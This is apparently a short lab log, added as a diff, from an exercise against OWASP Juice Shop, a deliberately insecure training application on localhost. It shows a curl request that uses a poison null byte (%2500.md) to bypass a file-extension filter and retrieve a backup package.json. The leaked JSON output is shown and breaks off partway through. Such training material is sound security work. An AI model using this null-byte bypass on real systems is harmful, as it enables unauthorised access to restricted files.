@@ -1,0 +1,31 @@
+# A03 Software Supply Chain Failures  --  leaked package.json.bak via Poison Null Byte  (tool: curl)
+
+$ curl -s 'http://localhost:3000/ftp/package.json.bak%2500.md' | head -28
+{
+  "name": "juice-shop",
+  "version": "6.2.0-SNAPSHOT",
+  "description": "An intentionally insecure JavaScript Web Application",
+  "homepage": "http://owasp-juice.shop",
+  "author": "Björn Kimminich <bjoern.kimminich@owasp.org> (https://kimminich.de)",
+  "contributors": [
+    "Björn Kimminich",
+    "Jannik Hollenbach",
+    "Aashish683",
+    "greenkeeper[bot]",
+    "MarcRler",
+    "agrawalarpit14",
+    "Scar26",
+    "CaptainFreak",
+    "Supratik Das",
+    "JuiceShopBot",
+    "the-pro",
+    "Ziyang Li",
+    "aaryan10",
+    "m4l1c3",
+    "Timo Pagel",
+    "..."
+  ],
+  "private": true,
+  "keywords": [
+    "web security",
+    "web application security",
